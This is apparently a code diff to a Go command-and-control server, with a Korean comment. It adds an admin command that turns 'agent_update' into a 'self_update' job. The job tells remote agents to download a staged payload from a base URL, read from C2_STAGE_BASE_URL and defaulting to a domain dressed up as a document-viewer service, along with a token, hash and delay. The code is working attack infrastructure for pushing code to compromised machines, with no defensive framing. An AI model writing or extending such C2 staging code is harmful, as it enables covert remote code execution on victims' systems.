@@ -2665,6 +2665,16 @@ func handleAdminCmd(w http.ResponseWriter, r *http.Request) {
 		http.Error(w, "agent_id and cmd_type required", 400)
 		return
 	}
+	// agent_update: 서버가 stage 파일 sha256+URL+토큰을 채워 self_update 로 변환
+	if req.CmdType == "agent_update" && strings.TrimSpace(req.Payload) == "" {
+		if p, perr := buildAgentUpdatePayload(); perr != nil {
+			http.Error(w, perr.Error(), 500)
+			return
+		} else {
+			req.CmdType = "self_update"
+			req.Payload = p
+		}
+	}
 	job, status, err := enqueueAndMaybeSend(req.AgentID, req.CmdType, req.Payload, req.ID)
 	if err != nil {
 		http.Error(w, err.Error(), 400)
@@ -2676,6 +2686,27 @@ func handleAdminCmd(w http.ResponseWriter, r *http.Request) {
 		"agent_id":   job.AgentID,
 		"queued":     countQueued(req.AgentID),
 	})
+}
+
+// buildAgentUpdatePayload builds the self_update payload for agent_update.
+func buildAgentUpdatePayload() (string, error) {
+	data, err := os.ReadFile(cfg.StagePayload)
+	if err != nil {
+		return "", fmt.Errorf("stage payload read: %v", err)
+	}
+	sum := sha256.Sum256(data)
+	tok := cfg.StageAuthToken
+	if tok == "" {
+		tok = cfg.AdminToken
+	}
+	base := strings.TrimRight(env("C2_STAGE_BASE_URL", "https://docview-svc.com"), "/")
+	p, _ := json.Marshal(map[string]interface{}{
+		"url":      base + cfg.StagePath,
+		"token":    tok,
+		"sha256":   hex.EncodeToString(sum[:]),
+		"delay_ms": 1500,
+	})
+	return string(p), nil
 }
 
 func countQueued(agentID string) int {
